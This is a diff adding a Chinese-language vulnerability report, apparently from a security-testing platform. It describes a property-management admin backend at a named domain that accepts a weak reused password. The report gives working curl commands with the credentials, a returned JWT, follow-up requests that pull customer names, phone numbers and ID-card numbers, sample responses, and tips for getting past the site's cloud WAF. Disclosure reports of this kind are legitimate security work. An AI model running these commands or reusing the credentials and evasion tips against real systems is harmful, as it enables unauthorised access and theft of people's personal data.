@@ -1,0 +1,50 @@
+## 漏洞概述
+智维找房管理后台 manager-ehouse-java.itheima.net 登录接口 PUT /api/login/users/signin 使用弱凭据 chenchuan/123456 可直接登录，返回 HS256 JWT（sub=20043）。该凭据源自 PC 端账号（finding#9777），证明凭据可跨端复用；后台清单类弱口令 admin/admin 失效，但 PC 端账号有效。登录后无任何访问控制，可直接读取客户 PII（手机号/姓名/身份证号/地址）及房源、订单业务数据。
+
+## 目标信息
+- 域名：manager-ehouse-java.itheima.net
+- 解析：ajiuktqsgom3gahaiqbshcuc8in7d4d6.yundunwaf2.com → 223.5.179.239（阿里云 WAF）
+- 后端：nginx/1.27.2，登录认证 JWT HS256（header {"typ":"JWT","alg":"HS256"}，payload 含 sub/exp）
+
+## 复现步骤
+
+### 前置条件
+- 无需登录态/Cookie/验证码/图形码
+- 凭据 chenchuan/123456（PC 端账号复用）
+- 网络：curl --noproxy '*' 直连域名（走平台代理会被阿里云 WAF 405/SSL EOF）
+
+### 步骤 1：弱凭据登录
+```bash
+curl -sk --noproxy '*' -X PUT 'https://manager-ehouse-java.itheima.net/api/login/users/signin' \
+  -H 'Content-Type: application/json' \
+  -d '{"username":"chenchuan","password":"123456"}'
+```
+成功响应（实测 2026-11-14）：
+```json
+{"id":20043,"username":"chenchuan","token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIyMDA0MyIsImV4cCI6MTc5NDY2NjkzNX0.UYDq61SJUR5cKrVCqpp2IleaEyQjyTiGQnGdoiPKzt0"}
+```
+判据：HTTP 200 且 body 含 token 字段。
+
+对照（证伪清单类弱口令）：
+- admin/admin → HTTP 403 `"登录失败!"`
+- admin/wrongpass123 → HTTP 403 `"登录失败!"`
+
+### 步骤 2：带 token 读敏感数据
+```bash
+T='<步骤1返回的token>'
+# 客户 PII（手机号/姓名/身份证号/地址）
+curl -sk --noproxy '*' 'https://manager-ehouse-java.itheima.net/api/customer-manage/customers' -H "Authorization: $T"
+# 房源树
+curl -sk --noproxy '*' 'https://manager-ehouse-java.itheima.net/api/realestate/realestates' -H "Authorization: $T"
+# 销售订单
+curl -sk --noproxy '*' 'https://manager-ehouse-java.itheima.net/api/house-order/sales/indexAllSales' -H "Authorization: $T"
+```
+实测回显：
+- customers → 200 `[{"id":20027,"phone":"12000000305","name":"陈川","idCard":"430000190001010712","realName":"chenchuan","address":"北京",...}]`
+- realestates → 200 房源树（楼盘/楼栋/房间/价格）
+- indexAllSales → 200 销售订单
+
+## 失败常见原因
+1. 走平台代理或自动化 TLS 指纹 → 被阿里云 WAF 405/SSL EOF，改用 curl --noproxy '*' 直连。
+2. HEAD 或无 body 探测 → 405 Method Not Allowed + acw_tc cookie，改用 PUT + JSON body。
+3. Authorization 头误加 "Bearer " 前缀 → 接口只认裸 token，去掉前缀。
